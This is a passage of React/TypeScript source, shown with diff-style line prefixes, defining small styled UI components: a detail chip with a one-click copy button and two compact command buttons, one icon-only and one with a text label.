+   586→   586→  );
+   587→   587→}
+   588→   588→
+   589→   589→/* Detail chip — full readable text + 1-click copy button */
+   590→   590→function DetailChip({ icon, label, value, onCopy, copied }: {
+   591→   591→  icon: React.ReactNode; label: string; value: string; onCopy: () => void; copied: boolean;
+   592→   592→}) {
+   593→   593→  return (
+   594→   594→    <div style={{
+   595→   595→      display: 'flex', alignItems: 'center', gap: '4px',
+   596→   596→      backgroundColor: '#0A0A0A', borderRadius: '5px', padding: '4px 7px',
+   597→   597→      border: '1px solid #1A1A1A',
+   598→   598→    }}>
+   599→   599→      {icon}
+   600→   600→      <span style={{ fontSize: '9px', color: '#444', textTransform: 'uppercase', letterSpacing: '0.03em' }}>{label}</span>
+   601→   601→      <span style={{ fontSize: '12px', color: '#DDD', fontFamily: 'monospace', whiteSpace: 'nowrap' }}>{value}</span>
+   602→   602→      <button onClick={onCopy} style={{
+   603→   603→        background: 'none', border: 'none', cursor: 'pointer', padding: 0,
+   604→   604→        display: 'flex', alignItems: 'center', marginLeft: '2px',
+   605→   605→      }} aria-label={`Copy ${label}`}>
+   606→   606→        {copied ? <Check size={11} color='#10B981' /> : <Copy size={11} color='#555' />}
+   607→   607→      </button>
+   608→   608→    </div>
+   609→   609→  );
+   610→   610→}
+   611→   611→
+   612→   612→/* Compact icon-only command button */
+   613→   613→function CmdBtn({ onClick, bg, icon }: { onClick: () => void; bg: string; icon: React.ReactNode }) {
+   614→   614→  return (
+   615→   615→    <button onClick={onClick} style={{
+   616→   616→      width: '26px', height: '26px', borderRadius: '5px', backgroundColor: bg,
+   617→   617→      border: 'none', cursor: 'pointer', display: 'flex', alignItems: 'center', justifyContent: 'center',
+   618→   618→      flexShrink: 0,
+   619→   619→    }}>
+   620→   620→      {icon}
+   621→   621→    </button>
+   622→   622→  );
+   623→   623→}
+   624→   624→
+   625→   625→/* Command button with label — icon + text, bigger and more visible */
+   626→   626→function CmdBtnLabeled({ onClick, bg, icon, label }: { onClick: () => void; bg: string; icon: React.ReactNode; label: string }) {
+   627→   627→  return (
+   628→   628→    <button onClick={onClick} style={{
+   629→   629→      height: '28px', borderRadius: '5px', backgroundColor: bg,
+   630→   630→      border: 'none', cursor: 'pointer', display: 'flex', alignItems: 'center',
+   631→   631→      justifyContent: 'center', gap: '3px', padding: '0 6px', flexShrink: 0,
+   632→   632→    }}>
+   633→   633→      {icon}
+   634→   634→      <span style={{ fontSize: '9px', fontWeight: 600, color: '#FFF', whiteSpace: 'nowrap' }}>{label}</span>
+   635→   635→    </button>
+   636→   636→  );
+   637→   637→}
+   638→   638→
